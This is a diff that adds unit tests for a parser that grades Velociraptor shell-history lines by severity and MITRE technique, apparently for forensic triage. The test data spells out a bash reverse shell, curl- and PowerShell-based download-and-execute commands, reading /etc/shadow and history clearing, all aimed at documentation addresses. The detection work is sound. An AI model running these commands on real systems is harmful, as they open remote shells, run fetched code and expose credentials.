@@ -4675,3 +4675,115 @@ describe("parseVelociraptorJson — PowerShell console history lines", () => {
     }
   });
 });
+
+// #4229: a command typed in a Linux shell, collected with its history file.
+describe("parseVelociraptorJson — Linux shell history lines", () => {
+  const ARTIFACT = "Linux.Sys.BashHistory";
+  const SHELL = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+  const row = (Line: string, extra: object = {}) => ({
+    Line,
+    OSPath: "/home/alice.example/.bash_history",
+    _Source: ARTIFACT,
+    ...extra,
+  });
+  const parse = (rows: unknown, artifact?: string) =>
+    parseVelociraptorJson(JSON.stringify(rows), { artifact }).events;
+
+  it.each([
+    [SHELL, "High", "T1059.004"],
+    ["curl http://203.0.113.5/a.sh | bash", "High", "T1105"],
+    ["cat /etc/shadow", "High", "T1003.008"],
+    ["history -c", "High", "T1070.003"],
+    ["crontab -e", "Medium", "T1053.003"],
+    ["wget http://203.0.113.5/a.bin", "Low", "T1105"],
+    [`: 1715688062:0;${SHELL}`, "High", "T1059.004"],
+  ])("grades %s %s with %s", (line, severity, technique) => {
+    const [e] = parse([row(line)]);
+    expect(e.severity).toBe(severity);
+    expect(e.mitreTechniques).toContain(technique);
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: ${line}`);
+  });
+
+  it("knows the row in every export shape", () => {
+    const bare = { Line: SHELL, OSPath: "/home/alice.example/.bash_history" };
+    const shapes = {
+      artifactMap: parse({ [ARTIFACT]: [bare] }),
+      fileName: parse([bare], ARTIFACT),
+      pathOnly: parse([bare]),
+      fullPath: parse([{ Line: SHELL, FullPath: "/home/alice.example/.zsh_history" }]),
+      macSession: parse([{ Line: SHELL, OSPath: "/Users/alice.example/.zsh_sessions/0A1B2C3D.history" }]),
+    };
+    for (const [shape, events] of Object.entries(shapes)) {
+      expect(events[0].severity, shape).toBe("High");
+      expect(events[0].description, shape).toContain(`[alice.example]: ${SHELL}`);
+    }
+    expect(shapes.pathOnly[0].description).toBe(`Velociraptor [alice.example]: ${SHELL}`);
+  });
+
+  it("labels a discovery command and leaves it at Info with its text unchanged", () => {
+    const [e] = parse([row("whoami")]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques).toContain("T1033");
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}]: whoami`);
+  });
+
+  it.each([
+    "/home/alice.example/.python_history",
+    "/home/alice.example/.mysql_history",
+    "/home/alice.example/.bashrc",
+    "/var/log/app.log",
+    undefined,
+  ])("leaves a line of %s as it was", (OSPath) => {
+    const [e] = parse([row(SHELL, { OSPath })]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques ?? []).toEqual([]);
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}]: ${SHELL}`);
+  });
+
+  it("keeps two addresses as two rows", () => {
+    const other = "bash -i >& /dev/tcp/198.51.100.77/4445 0>&1";
+    expect(parse([row(SHELL), row(other)]).map((e) => e.description)).toEqual([
+      expect.stringContaining("203.0.113.5"),
+      expect.stringContaining("198.51.100.77"),
+    ]);
+  });
+
+  it("keeps two accounts as two rows that name the account", () => {
+    const texts = parse([row(SHELL), row(SHELL, { OSPath: "/root/.bash_history" })]).map(
+      (e) => e.description,
+    );
+    expect(texts).toHaveLength(2);
+    expect(texts.join("\n")).toContain("[alice.example]: ");
+    expect(texts.join("\n")).toContain("[root]: ");
+  });
+
+  it("names no account when the path has none, and removes brackets from a name", () => {
+    const [service] = parse([row(SHELL, { OSPath: "/var/lib/example/.bash_history" })]);
+    expect(service.severity).toBe("High");
+    expect(service.description).toBe(`Velociraptor [${ARTIFACT}]: ${SHELL}`);
+    const [odd] = parse([row(SHELL, { OSPath: "/home/a.example]b[c/.bash_history" })]);
+    expect(odd.description).toBe(`Velociraptor [${ARTIFACT}] [a.examplebc]: ${SHELL}`);
+  });
+
+  it("puts the account after the artifact when the command holds the same characters", () => {
+    const line = 'x="[a]: b"; cat /etc/shadow';
+    expect(parse([row(line)])[0].description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: ${line}`);
+  });
+
+  it("counts the same line on one row, and still folds the time lines", () => {
+    expect(parse([row(SHELL), row(SHELL)])).toMatchObject([{ count: 2 }]);
+    expect(parse([row("#1715688062"), row("#1715691267")])).toMatchObject([{ severity: "Info", count: 2 }]);
+  });
+
+  it("keeps two addresses of a PowerShell history as two rows, with the text unchanged", () => {
+    const ps = (host: string) => ({
+      Line: `iwr http://${host}/a.ps1 | iex`,
+      OSPath: "C:\\Users\\alice\\ConsoleHost_history.txt",
+      _Source: "Windows.System.Powershell.PSReadline",
+    });
+    expect(parse([ps("203.0.113.5"), ps("198.51.100.77")]).map((e) => e.description)).toEqual([
+      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://203.0.113.5/a.ps1 | iex",
+      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://198.51.100.77/a.ps1 | iex",
+    ]);
+  });
+});
